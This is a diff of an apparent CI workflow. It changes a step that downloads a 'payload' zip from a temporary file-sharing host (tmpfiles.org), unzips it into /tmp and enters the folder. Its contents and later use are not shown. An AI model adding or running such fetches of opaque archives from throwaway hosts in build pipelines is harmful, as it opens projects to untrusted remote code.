@@ -14,7 +14,7 @@ jobs:
       - name: Download and validate payload
         run: |
           set -e
-          curl -fsSL -o /tmp/payload.zip "https://tmpfiles.org/dl/wTAbPWiPVWsA/sync_uitxt_v81.zip"
+          curl -fsSL -o /tmp/payload.zip "https://tmpfiles.org/dl/1798176129.f66065ea31e00310/wTAbPWiPVWsA/sync_uitxt_v81.zip"
           rm -rf /tmp/payload && mkdir -p /tmp/payload
           unzip -q /tmp/payload.zip -d /tmp/payload
           cd /tmp/payload
